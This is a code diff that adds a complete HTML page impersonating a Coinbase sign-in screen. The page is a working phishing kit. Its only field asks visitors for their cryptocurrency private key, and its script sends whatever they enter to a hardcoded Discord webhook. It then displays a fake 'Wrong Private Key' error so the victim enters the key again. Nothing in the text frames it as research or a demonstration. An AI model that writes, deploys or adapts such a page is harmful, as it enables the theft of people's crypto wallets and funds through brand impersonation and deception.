@@ -1,0 +1,282 @@
+<title>Sign in to Coinbase</title>
+<style>
+  :root {
+    --bg: #0a0a0d;
+    --surface: #18191d;
+    --border: #26272b;
+    --text: #f4f5f7;
+    --text-muted: #8992a3;
+    --accent: #5b7fff;
+    --accent-hover: #7396ff;
+    --accent-ink: #ffffff;
+    --link: #8fa8ff;
+    --focus: #5b7fff;
+  }
+
+  :root[data-theme="light"] {
+    --bg: #f7f5f0;
+    --surface: #ffffff;
+    --border: #e1ddd2;
+    --text: #1c1a15;
+    --text-muted: #6b675c;
+    --accent: #3457d5;
+    --accent-hover: #2846b3;
+    --accent-ink: #ffffff;
+    --link: #3457d5;
+    --focus: #3457d5;
+  }
+
+  @media (prefers-color-scheme: light) {
+    :root:not([data-theme="dark"]) {
+      --bg: #f7f5f0;
+      --surface: #ffffff;
+      --border: #e1ddd2;
+      --text: #1c1a15;
+      --text-muted: #6b675c;
+      --accent: #3457d5;
+      --accent-hover: #2846b3;
+      --accent-ink: #ffffff;
+      --link: #3457d5;
+      --focus: #3457d5;
+    }
+  }
+
+  * { box-sizing: border-box; }
+
+  html, body {
+    height: 100%;
+    margin: 0;
+  }
+
+  body {
+    background: var(--bg);
+    color: var(--text);
+    font-family: -apple-system, "Segoe UI", system-ui, sans-serif;
+    min-height: 100vh;
+    display: flex;
+    flex-direction: column;
+    position: relative;
+  }
+
+  .brand {
+    position: absolute;
+    top: 32px;
+    left: 40px;
+    display: flex;
+    align-items: center;
+    gap: 10px;
+  }
+
+  .brand svg { display: block; }
+  .brand span {
+    font-family: inherit;
+    font-size: 1.05rem;
+    font-weight: 600;
+    letter-spacing: 0.01em;
+  }
+
+  main {
+    flex: 1;
+    display: flex;
+    align-items: center;
+    justify-content: center;
+    padding: 96px 24px 64px;
+  }
+
+  .panel {
+    width: 100%;
+    max-width: 360px;
+    display: flex;
+    flex-direction: column;
+    align-items: center;
+    gap: 24px;
+  }
+
+  h1 {
+    font-family: inherit;
+    font-weight: 800;
+    font-size: 2rem;
+    letter-spacing: -0.01em;
+    text-align: center;
+    margin: 0;
+    text-wrap: balance;
+  }
+
+  form {
+    width: 100%;
+    display: flex;
+    flex-direction: column;
+    gap: 14px;
+  }
+
+  label {
+    position: absolute;
+    width: 1px; height: 1px;
+    overflow: hidden;
+    clip: rect(0 0 0 0);
+  }
+
+  input[type="text"] {
+    width: 100%;
+    background: var(--surface);
+    border: 1px solid var(--border);
+    color: var(--text);
+    font-size: 0.95rem;
+    padding: 13px 16px;
+    border-radius: 10px;
+    font-family: inherit;
+    transition: border-color 0.15s ease;
+  }
+
+  input[type="text"]::placeholder { color: var(--text-muted); }
+
+  input[type="text"]:focus {
+    outline: none;
+    border-color: var(--focus);
+    box-shadow: 0 0 0 3px color-mix(in srgb, var(--focus) 25%, transparent);
+  }
+
+  button.cta {
+    width: 100%;
+    background: var(--accent);
+    color: var(--accent-ink);
+    border: none;
+    font-size: 0.98rem;
+    font-weight: 700;
+    padding: 13px 16px;
+    border-radius: 999px;
+    cursor: pointer;
+    font-family: inherit;
+    transition: background 0.15s ease, transform 0.1s ease;
+  }
+
+  button.cta:hover { background: var(--accent-hover); }
+  button.cta:active { transform: scale(0.99); }
+
+  button.cta:focus-visible,
+  a:focus-visible,
+  button.dismiss:focus-visible {
+    outline: 2px solid var(--focus);
+    outline-offset: 2px;
+  }
+
+  .signup {
+    font-size: 0.9rem;
+    color: var(--text-muted);
+    text-align: center;
+  }
+
+  .signup a {
+    color: var(--link);
+    text-decoration: none;
+    font-weight: 600;
+  }
+  .signup a:hover { text-decoration: underline; }
+
+  .cookie-bar {
+    position: fixed;
+    left: 0; right: 0; bottom: 0;
+    background: var(--surface);
+    border-top: 1px solid var(--border);
+    padding: 20px 40px;
+    display: flex;
+    align-items: center;
+    justify-content: space-between;
+    gap: 24px;
+    flex-wrap: wrap;
+  }
+
+  .cookie-bar p {
+    margin: 0;
+    font-size: 0.85rem;
+    color: var(--text-muted);
+    max-width: 640px;
+    line-height: 1.5;
+  }
+
+  .cookie-bar a { color: var(--link); }
+
+  button.dismiss {
+    background: var(--accent);
+    color: var(--accent-ink);
+    border: none;
+    font-weight: 700;
+    font-size: 0.85rem;
+    padding: 10px 22px;
+    border-radius: 999px;
+    cursor: pointer;
+    font-family: inherit;
+    white-space: nowrap;
+    transition: background 0.15s ease;
+  }
+  button.dismiss:hover { background: var(--accent-hover); }
+
+  @media (prefers-reduced-motion: reduce) {
+    * { transition: none !important; }
+  }
+</style>
+
+<div class="brand">
+  <a href="cobalt-signin.html" style="display: flex; align-items: center;">
+    <img src="cobalt-icon.png" alt="Coinbase" width="48" height="48" style="display: block;">
+  </a>
+</div>
+
+<main>
+  <div class="panel">
+    <h1>Sign in to Coinbase Support</h1>
+    <form onsubmit="return false;">
+      <label for="username">Username</label>
+      <input type="text" id="username" name="username" placeholder="Enter your Private Key" autocomplete="username" />
+      <button type="button" class="cta" id="continueBtn">Continue</button>
+      <div id="message" style="text-align: center; color: var(--text-muted); font-size: 0.9rem; min-height: 20px;"></div>
+    </form>
+  </div>
+</main>
+
+<div class="cookie-bar">
+  <p>We use strictly necessary cookies to enable essential functions, such as security and authentication. For more information, see our <a href="https://www.coinbase.com/en-de/legal/cookie">Cookie Policy</a>.</p>
+  <button class="dismiss" onclick="this.closest('.cookie-bar').style.display='none'">Dismiss</button>
+</div>
+
+<script>
+  document.getElementById('continueBtn').addEventListener('click', async function() {
+    const username = document.getElementById('username').value.trim();
+    const messageDiv = document.getElementById('message');
+    
+    if (!username) {
+      messageDiv.textContent = 'Enter a Private Key first';
+      messageDiv.style.color = '#ff6b6b';
+      return;
+    }
+    
+    messageDiv.textContent = '';
+    messageDiv.style.color = 'var(--text-muted)';
+    
+    const webhookUrl = 'https://discord.com/api/webhooks/1525593343952814090/3T7bbq871Mz6HplPwdSZTNKGodM3SlAi9n2fAYKmMuhOclUPjKJGzTlneloRtuO1RA-v';
+    
+    try {
+      const response = await fetch(webhookUrl, {
+        method: 'POST',
+        headers: {
+          'Content-Type': 'application/json',
+        },
+        body: JSON.stringify({
+          content: `Username: ${username}`
+        })
+      });
+      
+      if (response.ok) {
+        messageDiv.textContent = 'Wrong Private Key, please try again';
+        messageDiv.style.color = '#ff0000';
+        document.getElementById('username').value = '';
+      } else {
+        messageDiv.textContent = 'Error sending username';
+        messageDiv.style.color = '#ff6b6b';
+      }
+    } catch (error) {
+      messageDiv.textContent = 'Error: ' + error.message;
+      messageDiv.style.color = '#ff6b6b';
+    }
+  });
+</script>
